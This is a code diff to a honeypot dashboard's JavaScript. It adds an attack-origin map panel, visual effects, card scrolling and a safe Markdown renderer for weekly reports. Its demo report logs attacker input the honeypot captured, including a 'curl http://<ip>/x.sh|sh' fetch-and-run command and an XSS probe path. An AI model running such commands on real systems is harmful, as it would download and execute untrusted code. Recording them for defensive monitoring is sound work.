+const CALM={now:'nobody right now',time:'none yet',bans:'none yet',ai:'nobody yet',community:'none yet'}; /* short: they sit inside a ring */
 /* ---------- rings round the headline numbers: progress to the next milestone ---------- */
 const RT=48;
 document.querySelectorAll('.k .ring svg').forEach(sv=>{
@@ -1206,10 +1291,91 @@ const draw=()=>{
   countTo($('kComm'),S.community,itr,CALM.community);ringSet('kComm',+S.community||0,itr);
   countTo($('pBan'),S.bans,itr);countTo($('pAi'),S.ai,itr);countTo($('pTime'),S.seconds,hrs);
   const tot=S.stages[0]||1;
-  $('stages').innerHTML=ST.map((s,i)=>`<div class="stage"><header><span>${i+1}. ${s[0]}</span><span class="mono">${it(S.stages[i])}</span></header><div class="bar" style="--c:${s[2]}"><i style="width:${Math.min(100,Math.max(2,S.stages[i]/tot*100))}%"></i></div><p>${s[1]}</p></div>`).join('');
-  const top=Object.values(S.countries).sort((a,b)=>b.n-a.n).slice(0,7),mx=top[0]?top[0].n:1;
-  $('ctry').innerHTML=top.map(c=>`<div><span>${esc(c.name)}</span><div class="bar" style="--c:var(--accent);margin:0"><i style="width:${c.n/mx*100}%"></i></div><span class="mono">${it(c.n)}</span></div>`).join('');
+  $('stages').innerHTML=ST.map((s,i)=>`<div class="stage"><header><span>${i+1}. ${s[0]}</span><span class="mono">${it(S.stages[i])}</span></header><div class="bar" style="--c:${s[2]}"><i style="width:${S.stages[i]?Math.min(100,Math.max(2,S.stages[i]/tot*100)):0}%"></i></div><p>${s[1]}</p></div>`).join('');
+  originDraw();
 };
+
+/* ---------- where they come from ---------- */
+// Seven countries and "the rest", a cable from each into the chip. An attack is a pulse in the
+// color of its stage: when it lands, the chip draws the country it came from. Real attacks only.
+const OR={top:7,list:[],cc:'',st:0,at:0,held:-1e9,shapes:null,seen:false,fly:0,key:'',acc:'#18f0ff',col:[]};
+const NS='http://www.w3.org/2000/svg',svgEl=(n,a,p)=>{const e=document.createElementNS(NS,n);for(const k in a)e.setAttribute(k,a[k]);p.append(e);return e};
+const orShape=cc=>{const s=OR.shapes&&OR.shapes[cc];if(!s)return null;
+  if(typeof s[5]==='string'){const b=atob(s[5]);s[5]=Uint8Array.from(b,c=>c.charCodeAt(0))}return s};
+const orSlot=cc=>Math.min(OR.list.findIndex(c=>c.cc===cc),OR.top);
+const originDraw=()=>{
+  OR.list=Object.entries(S.countries).filter(([,c])=>c.n>0).map(([cc,c])=>({cc,name:c.name||cc,n:c.n})).sort((a,b)=>b.n-a.n||(a.name<b.name?-1:1));
+  const L=OR.list,any=L.length>0,rest=L.slice(OR.top),W=$('cWays');OR.tot=L.reduce((s,c)=>s+c.n,0);OR.rest=rest.reduce((s,c)=>s+c.n,0);
+  $('cNone').hidden=any;$('cUp').hidden=$('cKey').hidden=!any;if(!any)return;
+  const rows=L.slice(0,OR.top);if(rest.length)rows.push({cc:'',name:rest.length+' more',n:OR.rest});
+  while(W.children.length>rows.length)W.lastChild.remove();
+  while(W.children.length<rows.length)W.insertAdjacentHTML('beforeend','<button type="button"><span class="n"></span><span class="m" aria-hidden="true"><i></i></span><span class="q"></span></button>');
+  rows.forEach((c,i)=>{const b=W.children[i],[n,m,q]=b.children;b.dataset.cc=c.cc;b.className=c.cc?'':'rest';b.title=c.cc?c.name:'Show the other countries, one at a time';
+    n.textContent=c.name;q.textContent=it(c.n);m.firstChild.style.width=c.cc?c.n/L[0].n*100+'%':0});
+  if(orSlot(OR.cc)<0){const e=(S.feed||[]).find(e=>!e.kind&&S.countries[e.cc]);orShow(e?e.cc:L[0].cc,e?e.stage:0,true)}else orText();
+  originWires();
+};
+const orText=()=>{const i=OR.list.findIndex(c=>c.cc===OR.cc),c=OR.list[i];if(!c)return;const s=orShape(c.cc),p=c.n/OR.tot*100;
+  $('cRank').textContent='No. '+(i+1);$('cPos').textContent=s?`${Math.abs(s[0]).toFixed(1)}${s[0]<0?'S':'N'} ${Math.abs(s[1]).toFixed(1)}${s[1]<0?'W':'E'}`:'';
+  $('cLast').textContent=OR.st?['stuck in the tarpit','fell for a decoy','banned'][OR.st-1]:'';$('cName').textContent=c.name;$('cPc').textContent=p<.1?'<0.1%':p.toFixed(1)+'%';$('cNum').textContent=it(c.n)+(c.n===1?' attack':' attacks');
+  const k=orSlot(c.cc);[...$('cWays').children].forEach((b,j)=>b.setAttribute('aria-pressed',j===k));
+  $('cUp').querySelectorAll('.wire,.plug').forEach(w=>w.classList.toggle('on',+w.dataset.i===k))};
+const orShow=(cc,st,quiet)=>{OR.cc=cc;OR.st=Math.min(3,Math.max(0,+st||0));OR.at=quiet?-1e9:performance.now();
+  const h=$('cChip');h.className='';void h.offsetWidth;h.className=(OR.st?'g'+OR.st:'')+(OR.st&&!quiet?' zap':'');orText();orPaint(performance.now())};
+// the cables: as thick as the share of each, closing in on the middle as far as 45 degrees allow
+const originWires=()=>{
+  const U=$('cUp'),W=$('cWays'),x0=W.offsetWidth+3,x1=$('cChip').offsetLeft,H=U.offsetHeight;if(!W.offsetWidth)return;
+  const rows=[...W.children],n=rows.map(b=>b.dataset.cc?S.countries[b.dataset.cc].n:OR.rest),mx=Math.max(...n),th=n.map(v=>Math.max(1.5,Math.round(v/mx*36)/2));
+  const key=[x0,x1,H,...th].join();if(key===OR.key)return;OR.key=key;
+  U.querySelector('svg')?.remove();const g=svgEl('svg',{'aria-hidden':'true'},U),run=x1-x0-16,a=rows.map(b=>b.offsetTop+b.offsetHeight/2+8);
+  let y=(H-th.reduce((s,t)=>s+t+6,-6))/2;const c=th.map(t=>{y+=t+6;return y-6-t/2}),k=Math.min(1,run/Math.max(1,...c.map((v,i)=>Math.abs(v-a[i]))));
+  th.forEach((t,i)=>{const b=a[i]+(c[i]-a[i])*k,o=rows[i].dataset.cc?'':' rest';
+    svgEl('path',{class:'wire'+o,'data-i':i,d:`M${x0} ${a[i]}H${x1-10-Math.abs(b-a[i])}L${x1-10} ${b}H${x1}`,'stroke-width':t},g);
+    svgEl('rect',{class:'plug'+o,'data-i':i,x:x1-5,y:b-t/2-2,width:8,height:t+4},g)});
+  orText()};
+$('cWays').addEventListener('click',e=>{const b=e.target.closest('button');if(!b)return;OR.held=performance.now();
+  // "the rest" goes through them, from the busiest
+  const i=OR.list.findIndex(c=>c.cc===OR.cc);orShow(b.dataset.cc||OR.list[i>=OR.top&&i+1<OR.list.length?i+1:OR.top].cc,0)});
+let orNext=0;
+const originLand=(cc,st)=>{clearTimeout(orNext);if(performance.now()-OR.held<9000)return; // you picked one: it stays a little
+  const w=900-(performance.now()-OR.at);if(w>0&&!STILL)orNext=setTimeout(()=>originLand(cc,st),w);else orShow(cc,st,STILL)};
+const originHit=e=>{
+  if(!S.countries[e.cc])return;const st=Math.min(3,Math.max(1,+e.stage||1));
+  if(STILL)return originLand(e.cc,st);
+  const w=$('cUp').querySelector(`.wire[data-i="${orSlot(e.cc)}"]`);
+  if(!w||!OR.seen||document.hidden||OR.fly>7)return originLand(e.cc,st);
+  OR.fly++;const len=w.getTotalLength(),t0=performance.now(),ps=[1,.6,.3].map((o,k)=>svgEl('rect',{class:'pulse g'+st,width:12-k*3,height:6-k,x:-6,y:k/2-3,opacity:o},w.parentNode));
+  const go=t=>{const u=Math.min(1,(t-t0)/700);
+    if(u===1||!w.isConnected){ps.forEach(p=>p.remove());OR.fly--;originLand(e.cc,st);return}
+    ps.forEach((p,k)=>{const l=len*Math.min(1,Math.max(0,u*1.12-k*.06))**1.6,a=w.getPointAtLength(l),b=w.getPointAtLength(Math.min(len,l+2));p.setAttribute('transform',`translate(${a.x} ${a.y}) rotate(${Math.atan2(b.y-a.y,b.x-a.x)*57.3})`)});
+    requestAnimationFrame(go)};
+  requestAnimationFrame(go)};
+const orArt=$('cArt'),orX=orArt.getContext('2d'),orRnd=i=>{const v=Math.sin(i*127.1)*43758.5;return v-Math.floor(v)};
+const orPaint=now=>{
+  const x=orX,D=Math.min(2,devicePixelRatio||1),W=orArt.clientWidth,H=orArt.clientHeight;if(!W)return;
+  if(orArt.width!==Math.round(W*D)||orArt.height!==Math.round(H*D)){orArt.width=Math.round(W*D);orArt.height=Math.round(H*D)}
+  if(!(now-OR.read<1000)){OR.read=now;OR.acc=getComputedStyle($('cPc')).color;const r=getComputedStyle(document.documentElement);OR.col=['',...['--yellow','--violet','--red'].map(v=>r.getPropertyValue(v).trim())]}
+  x.setTransform(D,0,0,D,0,0);x.clearRect(0,0,W,H);
+  const s=orShape(OR.cc),dots=s?s[5]:[],big=dots.length>0,t=STILL?9:(now-OR.at)/1000,q=1-(1-Math.min(1,t/.6))**3,e=1-q,fl=Math.max(0,1-t/1.4),hue=OR.st&&fl>.05?OR.col[OR.st]:OR.acc;
+  const hud=$('cHud').offsetTop,top=hud+$('cLast').offsetTop+$('cLast').offsetHeight+16,bot=hud+$('cName').offsetTop-20,cx=W/2,cy=(top+bot)/2;
+  x.strokeStyle=OR.acc;x.globalAlpha=.07;x.lineWidth=1;x.beginPath();for(let g=cx%22;g<W;g+=22){x.moveTo(g,3);x.lineTo(g,H-3)}for(let g=cy%22;g<H;g+=22){x.moveTo(3,g);x.lineTo(W-3,g)}x.stroke();
+  const k=big?Math.min((W-40)/s[2],(bot-top)/s[3]):0,ox=cx-k*(big?s[2]:0)/2,oy=cy-k*(big?s[3]:0)/2,scan=STILL?-99:top-20+(now/2800%1)*(bot-top+40);
+  if(big){const r=Math.max(1,Math.min(k*s[4]*.37,5));
+    // the dots pour in from the cables, on the left, and settle; a band of light keeps going over them
+    for(let l=0;l<(q<1?3:1);l++)for(let i=0;i<dots.length;i+=2){
+      const px=(ox+dots[i]/255*k)*q+(orRnd(i)*W*.25+[0,-8,8][l])*e,py=(oy+dots[i+1]/255*k)*q+(cy+(orRnd(i+1)-.5)*70)*e,g=Math.exp(-(((py-scan)/13)**2));
+      x.globalAlpha=l?.35:Math.min(1,.82+g*.2);x.fillStyle=l===1?OR.col[3]:l===2?'#3aa0ff':OR.st&&orRnd(i*3)<fl*1.6?OR.col[OR.st]:g>.35?'#e9fdff':OR.acc;x.beginPath();x.arc(px,py,r*(1+g*.35),0,7);x.fill()}
+  }else{ // a city state, a small island, or no outline: a point and its echo
+    for(let j=0;j<3;j++){const u=STILL?(j+1)/3:(now/2400+j/3)%1;x.globalAlpha=(1-u)*.8;x.strokeStyle=hue;x.beginPath();x.arc(cx,cy,6+u*Math.min(W,bot-top)*.4,0,7);x.stroke()}
+    x.globalAlpha=1;x.fillStyle='#e9fdff';x.beginPath();x.arc(cx,cy,5,0,7);x.fill()}
+  const m=big?9:30,bw=big?k*s[2]/2:0,bh=big?k*s[3]/2:0,l=Math.max(8,cx-bw-m-e*36),R=W-l,T=cy-bh-m-e*36,B=cy+bh+m+e*36;
+  x.globalAlpha=1;x.strokeStyle=hue;x.lineWidth=2;x.beginPath();for(const[a,b,u,v]of[[l,T,1,1],[R,T,-1,1],[l,B,1,-1],[R,B,-1,-1]]){x.moveTo(a+12*u,b);x.lineTo(a,b);x.lineTo(a,b+12*v)}x.stroke()};
+{let last=0,on=false;const loop=t=>{if(!OR.seen){on=false;return}if(t-last>30){last=t;orPaint(t)}requestAnimationFrame(loop)};
+new IntersectionObserver(es=>{OR.seen=es[es.length-1].isIntersecting;
+  if(OR.seen&&!OR.shapes){OR.shapes={};fetch('globe/shapes.json').then(r=>r.ok?r.json():{}).then(d=>{OR.shapes=d;orText();orPaint(performance.now())}).catch(()=>{})}
+  if(OR.seen&&!STILL&&!on){on=true;requestAnimationFrame(loop)}},{rootMargin:'100px'}).observe($('ctry'));
+new ResizeObserver(()=>{if(OR.list.length){originWires();orPaint(performance.now())}}).observe($('cUp'))}
+
 const feed=$('feed');
 // evLabel: kinded events are our own actions (reports, unbans, errors), labeled
 // apart from the attack stages so "reported to AbuseIPDB" cannot pass for a ban.
@@ -1221,7 +1387,7 @@ const line=e=>{
   const t=e.t?new Date(e.t):new Date();
   if(!PUBLIC&&e.ip)d.dataset.ip=e.ip;
   d.innerHTML=`<span class="t">${t.toLocaleTimeString('en-GB')}</span> <span class="${cls}">[${lab}]</span> <span class="ip">${esc(e.ip)}</span> ${esc(e.country)} · ${esc(e.msg)}`;
-  feed.prepend(d);while(feed.children.length>40)feed.lastChild.remove();
+  feed.querySelector('.empty')?.remove();feed.prepend(d);while(feed.children.length>40)feed.lastChild.remove();
 };
 // the globe is never dead: with nothing new for a while it replays, faintly, an arc
 // from the last hour
@@ -1245,6 +1411,7 @@ const onEvent=(e,count)=>{
     const c=S.countries[e.cc]||(S.countries[e.cc]={name:e.country,n:0});c.n++;
   }
   draw();
+  if(count&&!e.kind)originHit(e);
 };
 
 /* ---------- replay shell ---------- */
@@ -1269,14 +1436,16 @@ const play=async()=>{
     for(const [i,c] of replay.entries()){
       const p=outParts(c.out);
       for(const [k,t,sp] of [['p',promptOf(c.host),0],['c',c.cmd+'\n',60],['o',p.head,6]]){
+        if(my!==gen)return; // another replay took the screen
         const s=document.createElement('span');s.className=k;term.append(s);
         if(!sp)s.textContent=t;else for(const ch of t){if(my!==gen)return;s.textContent+=ch;if(ch==='\n')toEnd();await wait(sp)}
         toEnd();
       }
+      if(my!==gen)return;
       if(p.rest){const w=document.createElement('span');w.className='o';
         if(EXPAND.has('r:'+i))outFill(w,p.rest,c.trunc);else outRest(w,'r:'+i,p.rest,c.trunc,p.nl);
         term.append(w);toEnd()}
-      if(c.ice){await wait(350);const s=span('ice','');term.append(s);
+      if(c.ice){await wait(350);if(my!==gen)return;const s=span('ice','');term.append(s);
         for(const ch of iceText(c)){if(my!==gen)return;s.textContent+=ch;await wait(18)}toEnd()}
       await wait(500);
     }
@@ -1322,6 +1491,9 @@ const outNode=(key,out,trunc)=>{
   w.append(document.createTextNode(p.head));outRest(w,key,p.rest,trunc,p.nl);
   return w;
 };
+// What AbuseIPDB already knows about an address: a plain link, nothing is sent and no key is needed.
+// Private only: the public page never shows an address, so it gets no link.
+const abuseLink=ip=>PUBLIC?'':`<a class="abuselink" href="https://www.abuseipdb.com/check/${encodeURIComponent(ip)}" target="_blank" rel="noopener noreferrer" title="What AbuseIPDB already knows about this address">AbuseIPDB page</a>`;
 const ipBtn=ip=>{if(PUBLIC)return span('ip',ip);const e=document.createElement('button');e.type='button';e.dataset.ip=ip;e.textContent=ip;e.title='Open the dossier';return e};
 const LABEL={data:'Customer data',aikeys:'AI API keys',dbcreds:'Database credentials',syspass:'System passwords and SSH keys',persist:'Persistence',payload:'Download and run',miner:'Crypto mining',botnet:'Botnet',tracks:'Covering tracks',recon:'Reconnaissance',hpcheck:'Checking for a honeypot'};
 const goals=ids=>(ids||[]).length?[span('goal','after: '+ids.slice(0,3).map(i=>LABEL[i]||i).join(', '))]:[];
@@ -1410,33 +1582,41 @@ let G=null,P={theme:'neon',globe:'wire',click:false,alarm:false,glitch:false,crt
 try{Object.assign(P,JSON.parse(localStorage.getItem('atlas-ice-prefs')||'{}'))}catch{}
 const savePrefs=()=>{try{localStorage.setItem('atlas-ice-prefs',JSON.stringify(P))}catch{}};
 const owned=u=>G&&G.level>=u.lv;
-// digital rain: a faint canvas of falling glyphs, only while the effect is on,
+// effects: the main deck saves which are on, every deck wears them; keep the block the same on each page
+// Digital rain: a faint canvas of falling glyphs, only while the effect is on,
 // the tab visible and motion allowed
-let RAIN=null;
-const rain=want=>{
-  if(!want||STILL){if(RAIN){clearInterval(RAIN.t);removeEventListener('resize',RAIN.rs);RAIN.c.remove();RAIN=null}return}
-  if(RAIN)return;
+let FXRAIN=null;
+const fxRain=want=>{
+  if(!want||STILL){if(FXRAIN){clearInterval(FXRAIN.t);removeEventListener('resize',FXRAIN.rs);FXRAIN.c.remove();FXRAIN=null}return}
+  if(FXRAIN)return;
   const c=document.createElement('canvas');c.id='fxrain';c.setAttribute('aria-hidden','true');document.body.append(c);
   const x=c.getContext('2d');let cols=[];
   const rs=()=>{c.width=innerWidth;c.height=innerHeight;cols=Array.from({length:Math.ceil(c.width/16)},()=>Math.random()*c.height/16|0)};rs();addEventListener('resize',rs);
   const t=setInterval(()=>{
     if(document.hidden)return;
     x.globalCompositeOperation='destination-out';x.fillStyle='rgba(0,0,0,.14)';x.fillRect(0,0,c.width,c.height);
-    x.globalCompositeOperation='source-over';x.fillStyle=RAIN.col;x.font='14px "JetBrains Mono",monospace';
+    x.globalCompositeOperation='source-over';x.fillStyle=FXRAIN.col;x.font='14px "JetBrains Mono",monospace';
     cols.forEach((y,i)=>{x.fillText(String.fromCharCode(0x30A0+Math.random()*96|0),i*16,y*16);cols[i]=y*16>c.height&&Math.random()>.97?0:y+1});
   },66);
-  RAIN={c,t,rs,col:'#18f0ff'};
+  FXRAIN={c,t,rs,col:getComputedStyle(document.documentElement).getPropertyValue('--accent').trim()||'#18f0ff'};
 };
-const grid=want=>{const g=$('fxgrid');if(want&&!g){const d=document.createElement('div');d.id='fxgrid';d.setAttribute('aria-hidden','true');document.body.append(d)}else if(!want&&g)g.remove()};
+const fxGrid=want=>{const g=document.getElementById('fxgrid');if(want&&!g){const d=document.createElement('div');d.id='fxgrid';d.setAttribute('aria-hidden','true');document.body.append(d)}else if(!want&&g)g.remove()};
+const wearFx=list=>{
+  document.body.classList.toggle('crt',list.includes('crt'));
+  for(const id of ['scan','frost','bloom'])document.body.classList.toggle('fx-'+id,list.includes(id));
+  fxGrid(list.includes('grid'));fxRain(list.includes('rain'));
+};
+const savedFx=()=>{try{return(localStorage.getItem('atlas-ice-fx')||'').split(',')}catch{return[]}};
+// end effects
 const applyPrefs=()=>{
   if(!G)return;
   const th=G.unlocks.find(u=>u.id===P.theme&&owned(u))||G.unlocks[0];
   document.documentElement.style.setProperty('--accent',th.color);
-  try{localStorage.setItem('atlas-ice-accent',th.color)}catch{} // the signal deck wears the same theme
+  try{localStorage.setItem('atlas-ice-accent',th.color)}catch{} // the other decks wear the same theme
   const gl=G.unlocks.find(u=>u.id===P.globe&&owned(u));setSkin(gl?gl.id:'wire',gl);
-  document.body.classList.toggle('crt',!!on('crt'));
-  for(const id of ['scan','frost','bloom'])document.body.classList.toggle('fx-'+id,!!on(id));
-  grid(!!on('grid'));rain(!!on('rain'));if(RAIN)RAIN.col=th.color;
+  const list=['crt','scan','frost','bloom','grid','rain'].filter(on);
+  try{localStorage.setItem('atlas-ice-fx',list.join())}catch{} // and the same effects
+  wearFx(list);if(FXRAIN)FXRAIN.col=th.color;
 };
 let AC=null;
 const beep=(f,d,type='square',vol=.04)=>{try{AC=AC||new AudioContext();const o=AC.createOscillator(),g=AC.createGain();o.type=type;o.frequency.value=f;g.gain.value=vol;g.gain.exponentialRampToValueAtTime(.0001,AC.currentTime+d);o.connect(g).connect(AC.destination);o.start();o.stop(AC.currentTime+d)}catch{}};
@@ -1551,27 +1731,35 @@ const drawBestiary=()=>{
   const left=B.species.length-found;
   $('speciesGrid').innerHTML=B.species.filter(x=>x.found).map(x=>`<div class="sp rar-${x.rarity}" title="${esc(x.desc)}"><div class="hex">${esc(initials(x.name))}</div><div><b>${esc(x.name)}</b><small>${esc(x.rarity)} · ${it(x.count)} seen</small></div></div>`).join('')
     +(left?`<div class="sp off"><div class="hex">+${left}</div><div><b>${left} species</b><small>still to find</small></div></div>`:'');
+  more('speciesGrid','species');
   const T=B.trophies||{};
   const caught=B.species.filter(x=>T[x.id]),miss=B.species.length-caught.length;
   $('trophies').innerHTML=caught.map(x=>cardHTML(T[x.id],`<div class="won">Trophy since ${ago(T[x.id].won)}</div>`)).join('')
     +(miss?`<div class="slot"><div><b>+${miss}</b>more trophies<br>to win</div></div>`:'');
   $('cards').innerHTML=B.cards.length?B.cards.map(c=>cardHTML(c)).join('')
     :'<p class="empty">No interesting attackers yet: give the traps a few hours.</p>';
+  cardsAt();
 };
+// the row of cards fades on the side where it goes on; the arrows move it by a screenful
+const cardsAt=()=>{const c=$('cards'),end=c.scrollWidth-c.clientWidth,l=c.scrollLeft>4,r=c.scrollLeft<end-4;
+  c.classList.toggle('l',l);c.classList.toggle('r',r);$('cardsL').disabled=!l;$('cardsR').disabled=!r;$('cardsL').hidden=$('cardsR').hidden=end<5};
+const cardsGo=d=>$('cards').scrollBy({left:d*Math.max(302,$('cards').clientWidth-120),behavior:STILL?'auto':'smooth'});
+$('cardsL').onclick=()=>cardsGo(-1);$('cardsR').onclick=()=>cardsGo(1);
+$('cards').addEventListener('scroll',cardsAt,{passive:true});new ResizeObserver(cardsAt).observe($('cards'));
 const drawWall=()=>{
   if(!WALLS)return;$('wallBox').hidden=false;
   const w=WALLS[wallTab];
   $('wNow').setAttribute('aria-pressed',wallTab==='current');$('wLast').setAttribute('aria-pressed',wallTab==='last');
   $('wLast').hidden=!WALLS.last;
   if(!w){$('wallWeek').textContent='';$('wall').innerHTML='<p class="empty">Nothing yet.</p>';return}
-  $('wallWeek').textContent=`Week ${w.week} · ${it(w.totalPasswords)} different passwords, ${it(w.totalCommands)} different commands`;
+  $('wallWeek').textContent=`Week ${w.week} · ${it(w.totalPasswords)}${w.morePasswords?' or more':''} different passwords, ${it(w.totalCommands)}${w.moreCommands?' or more':''} different commands`;
   const mx=Math.max(1,...w.passwords.map(x=>x.n));
   $('wall').innerHTML=`
     <div class="w"><h3>Most tried passwords</h3>${w.passwords.length?w.passwords.map(x=>`<div class="pwr"><div>${esc(x.k)||'(empty)'}<div class="bar" style="--c:var(--red)"><i style="width:${x.n/mx*100}%"></i></div></div><span>${it(x.n)}</span></div>`).join(''):'<p class="empty">No logins yet.</p>'}</div>
     <div class="w"><h3>Most patient bot</h3>${w.patient?`<div class="big">${dur(w.patient.sec)}</div><p style="margin:6px 0 0">${esc(w.patient.name)}</p><p class="small" style="margin:2px 0 0">${esc(w.patient.country||'Unknown')} · <span class="mono">${esc(w.patient.ip)}</span></p>`:'<p class="empty">No one yet.</p>'}
-      <h3 style="margin-top:18px">Species of the week</h3>${w.species.map((x,i)=>`<div class="pwr" style="font-family:inherit"><span>${i+1}. ${esc(x.k)}</span><span>${it(x.n)}</span></div>`).join('')||'<p class="empty">–</p>'}</div>
+      <h3 style="margin-top:18px">Species of the week</h3>${w.species.map((x,i)=>`<div class="pwr" style="font-family:inherit"><span>${i+1}. ${esc(x.k)}</span><span>${it(x.n)}</span></div>`).join('')||'<p class="empty">No species yet.</p>'}</div>
     <div class="w"><h3>Most creative command</h3>${w.creative?`<div class="quote">$ ${esc(w.creative)}</div>`:'<p class="empty">Nothing creative yet.</p>'}
-      <h3 style="margin-top:18px">Most typed commands</h3>${w.commands.map(x=>`<div class="pwr"><span style="overflow:hidden;text-overflow:ellipsis;white-space:nowrap">$ ${esc(x.k)}</span><span>${it(x.n)}</span></div>`).join('')||'<p class="empty">–</p>'}</div>
+      <h3 style="margin-top:18px">Most typed commands</h3>${w.commands.map(x=>`<div class="pwr"><span style="overflow:hidden;text-overflow:ellipsis;white-space:nowrap">$ ${esc(x.k)}</span><span>${it(x.n)}</span></div>`).join('')||'<p class="empty">No commands yet.</p>'}</div>
     <div class="w" style="grid-column:1/-1"><h3>Ransom notes collected</h3>${(w.ransoms||[]).length?w.ransoms.map(n=>`<div class="quote" style="margin-bottom:10px;color:var(--amber);border-color:var(--amber)">${esc(n.note)}<div class="small" style="margin-top:6px;font-family:'Chakra Petch',sans-serif">left in ${esc(n.where)} · ${esc(n.country||'Unknown')} · ${ago(n.t)}</div></div>`).join(''):'<p class="empty">No ransom notes yet: the fake databases are waiting.</p>'}
       <h3 style="margin-top:14px">Prompts sent to the stolen GPU</h3>${(w.prompts||[]).length?w.prompts.map(x=>`<div class="pwr"><span style="overflow:hidden;text-overflow:ellipsis;white-space:nowrap">&gt; ${esc(x.k)}</span><span>×${it(x.n)}</span></div>`).join(''):'<p class="empty">No GPU thieves yet.</p>'}
       <h3 style="margin-top:14px">Wallets they tried to drain the fake funds into</h3>${(w.heists||[]).length?w.heists.map(x=>`<div class="pwr"><span style="overflow:hidden;text-overflow:ellipsis;white-space:nowrap">${esc(x.k)}</span><span>×${it(x.n)}</span></div>`).join(''):'<p class="empty">No heists yet.</p>'}</div>`;
@@ -1607,11 +1795,16 @@ document.addEventListener('click',e=>{const b=e.target.closest('[data-boss]');if
 
 
 /* ---------- folded sections remember whether they were open ---------- */
-for(const d of document.querySelectorAll('details.fold')){
+for(const d of document.querySelectorAll('details.fold[data-fold]')){
   const k='atlas.fold.'+d.dataset.fold;
   try{d.open=localStorage.getItem(k)==='1'}catch{}
   d.addEventListener('toggle',()=>{try{localStorage.setItem(k,d.open?'1':'0')}catch{}});
 }
+/* ---------- on a phone: what is on this page, and long grids cut short until asked ---------- */
+const PARTS=[['term','Fake shell'],['nowRow','Event feed'],['canBox','Stolen keys'],['trapBox','Traps armed'],['famBox','Botnet families'],['bestBox','Bestiary'],['shameRow','Wall of shame'],['progress','Level and challenges'],['achBox','Achievements'],['unlockRow','Ranks and unlocks'],['repBox','Weekly report']];
+$('jump').addEventListener('toggle',()=>{if($('jump').open)$('jump').querySelector('nav').innerHTML=PARTS.filter(([id])=>$(id).checkVisibility()).map(([id,t])=>`<a href="#${id}">${t}</a>`).join('')});
+$('jump').addEventListener('click',e=>{const a=e.target.closest('a');if(!a)return;e.preventDefault();const to=$(a.hash.slice(1));$('jump').open=false;if(to.tagName==='DETAILS')to.open=true;to.scrollIntoView({behavior:STILL?'auto':'smooth',block:to.id==='term'?'center':'start'})});
+const more=(id,what)=>{const g=$(id),b=g.nextElementSibling;b.textContent=`Show all ${g.children.length} ${what}`;b.hidden=g.children.length<9;b.onclick=()=>{g.classList.remove('short');const n=g.children[8];n.tabIndex=-1;n.focus({preventScroll:true})}};
 /* ---------- time-lapse ---------- */
 let TLD=null,tlRun=null;
 const tlFetch=async()=>{if(TLD)return TLD;try{const r=await fetch('api/timelapse',{cache:'no-store'});if(r.ok)TLD=await r.json()}catch{}return TLD};
@@ -1771,6 +1964,7 @@ const drawDecoys=()=>{
   // only the traps that really run on this server; the rest go in one line below
   const every=[...DECOY,...AITRAP],armed=x=>!ARMED||ARMED.includes(x[0]),all=every.filter(armed),off=every.filter(x=>!armed(x)),fresh=x=>{const d=DEC[x[0]];return d&&d.last&&Date.now()-Date.parse(d.last)<864e5?1:0};
   $('decoys').innerHTML=tiles(all.map((x,i)=>[x,i]).sort((a,b)=>fresh(b[0])-fresh(a[0])||a[1]-b[1]).map(x=>x[0]));
+  more('decoys','traps');
   $('decoyOff').hidden=!off.length;
   $('decoyOff').innerHTML=off.length?`Not armed on this server: ${off.map(x=>`<b>${esc(x[1])}</b>`).join(', ')}.`:'';
 };
@@ -1829,31 +2023,53 @@ demo · dev · 2026-12-07 – 2026-12-14
 
 | Decoy | Hits | IPs | Depth | Bans | Time held | Change |
 |---|---:|---:|---:|---:|---:|---:|
-| tarpit | 1840 | 540 | 3.4 | 0 | 31h 12m | +14% |
-| wp | 960 | 88 | 10.9 | 41 | 0s | +6% |
+| \`tarpit\` | 1840 | 540 | 3.4 | 0 | 31h 12m | +14% |
+| \`wp\` | 960 | 88 | 10.9 | 41 | 0s | +6% |
 
-Silent this week: vector
+Silent this week: \`vector\`
 
 ## AI shell
 
 | Command | Sessions |
 |---|---:|
-| cat /proc/cpuinfo | 31 |
-| curl http://<ip>/x.sh\\|sh | 12 |
+| \`cat /proc/cpuinfo\` | 31 |
+| \`curl http://<ip>/x.sh\\|sh\` | 12 |
 
 ## Looked for, not found
 
 | Path | Requests |
 |---|---:|
-| /.git/HEAD **new** | 77 |
-| /<script>alert(1)<\/script> | 3 |
+| \`/.git/HEAD\` **new** | 77 |
+| \`/<script>alert(1)<\/script>\` | 3 |
 
 ## New this week
 
-- path: /.git/HEAD (77)
+- path: \`/.git/HEAD\` (77)
 `;
 let REPS=[],repCur=null;
-const repShow=(id,text)=>{repCur={id,text};$('repView').textContent=text;
+// The Markdown report as elements. It quotes what attackers typed, so everything goes in as text:
+// no HTML, no links. Only the forms report.go writes: titles, tables, lists, paragraphs.
+const mdView=text=>{
+  const out=document.createDocumentFragment(),el=(tag,to,cls)=>{const e=document.createElement(tag);if(cls)e.className=cls;to.append(e);return e};
+  const inline=(to,t)=>{for(const m of t.matchAll(/`([^`]*)`|\*\*(.+?)\*\*|\*([^*]+)\*|[^`*]+|[`*]/g)){
+    if(m[1]!==undefined)el('code',to).textContent=m[1];else if(m[2])el('b',to).textContent=m[2];else if(m[3])el('i',to).textContent=m[3];else to.append(m[0])}};
+  const cells=l=>l.replace(/^\|/,'').replace(/\|\s*$/,'').split(/(?<!\\)\|/).map(c=>c.trim().replaceAll('\\|','|'));
+  const lines=text.split('\n');
+  for(let i=0;i<lines.length;i++){
+    const l=lines[i],h=l.match(/^(##?) (.*)/);
+    if(!l.trim())continue;
+    if(h)inline(el(h[1]==='#'?'h3':'h4',out),h[2]);
+    else if(l[0]==='|'&&/^\|[-:| ]+$/.test(lines[i+1]||'')){
+      const num=cells(lines[i+1]).map(c=>c.endsWith(':')),t=el('table',el('div',out,'tw'));
+      const row=(to,tag,cs)=>{const r=el('tr',to);cs.forEach((c,k)=>inline(el(tag,r,num[k]?'n':''),c))};
+      row(el('thead',t),'th',cells(l));const body=el('tbody',t);
+      for(i++;(lines[i+1]||'')[0]==='|';)row(body,'td',cells(lines[++i]));
+    }else if(l.startsWith('- ')){const u=el('ul',out);inline(el('li',u),l.slice(2));while((lines[i+1]||'').startsWith('- '))inline(el('li',u),lines[++i].slice(2))}
+    else inline(el('p',out),l);
+  }
+  return out;
+};
+const repShow=(id,text)=>{repCur={id,text};$('repView').replaceChildren(mdView(text));$('repView').scrollTop=0;
   for(const b of $('repTabs').querySelectorAll('button[data-id],#repNow'))b.setAttribute('aria-pressed',String((b.dataset.id||'now')===id))};
 const repFetch=async(id,url,opt)=>{
   if(!LIVE){repShow(id,DEMO_REPORT);return}
